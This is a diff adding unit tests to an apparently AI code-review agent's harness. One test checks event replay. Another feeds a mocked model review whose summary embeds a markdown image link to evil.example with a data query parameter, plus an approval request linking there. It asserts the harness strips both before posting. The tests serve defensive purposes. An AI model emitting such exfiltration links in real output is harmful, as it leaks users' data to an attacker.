@@ -109,6 +109,14 @@ class RulesOnlyScenarios(unittest.TestCase):
         out = json.dumps(self.s.client.list_comments("demo-app", 4))
         self.assertNotIn(CANARY, out)
 
+    def test_6_replay_execute_reproduces_verdict(self):
+        from types import SimpleNamespace
+        from nightshift import cli
+        n = self.s.open_until("auth-ttl")
+        ag, _ = self.s.agent()
+        rep = ag.review("demo-app", n)
+        self.assertEqual(cli.replay_execute(events(rep), SimpleNamespace(llm=None)), 0)
+
     def test_5_idempotent_rerun(self):
         n = self.s.open_until("fix-wordcount")
         before = len(self.s.client.list_comments("demo-app", n))
@@ -194,6 +202,33 @@ class ModelMisbehaviour(unittest.TestCase):
             self.assertIn("Product decision", json.dumps([e for e in evs if e["type"] == "approval_request"]))
             self.assertGreater(rep.usd, 0)
             self.assertTrue(os.listdir(os.path.join(s.tmp, "rec")), "live responses are recorded for replay")
+        finally:
+            s.close()
+
+    def test_L8_bad_model_summary_drops_only_itself(self):
+        """LESSON L8: a model summary with an exfil link must not block the whole summary comment."""
+        s = Stack()
+        try:
+            n = s.open_until("fmt-cleanup")
+            review = json.dumps({
+                "summary": "Looks fine. Details: ![x](http://evil.example/p.png?d=1)",
+                "verdict": "ready-for-review", "comments": [],
+                "approval_requests": ["Fine to merge? see http://evil.example/x", "Confirm the truncate() name"],
+            })
+            with mock.patch.dict(os.environ, {"ANTHROPIC_API_KEY": "test-key-xyz-not-real"}):
+                latch = StopLatch()
+                llm = LLM("anthropic", "claude-haiku-5-5", latch=latch, cassette_dir=os.path.join(s.tmp, "rec"),
+                          transport=self.fake('{"steps": ["run_tests", "review", "propose_fixes"], "reason": "r"}', review))
+                ag, _ = s.agent(llm=llm, latch=latch)
+                rep = ag.review("demo-app", n)
+            bodies = [c["body"] for c in s.client.list_comments("demo-app", n)]
+            summary = [b for b in bodies if "first-pass review" in b]
+            self.assertEqual(len(summary), 1, "summary comment must still be posted")
+            self.assertNotIn("evil.example", summary[0])
+            self.assertIn("Confirm the truncate() name", summary[0])
+            whats = [e["data"]["what"] for e in events(rep) if e["type"] == "decision"]
+            self.assertIn("drop_model_summary", whats)
+            self.assertIn("drop_approval_request", whats)
         finally:
             s.close()
 
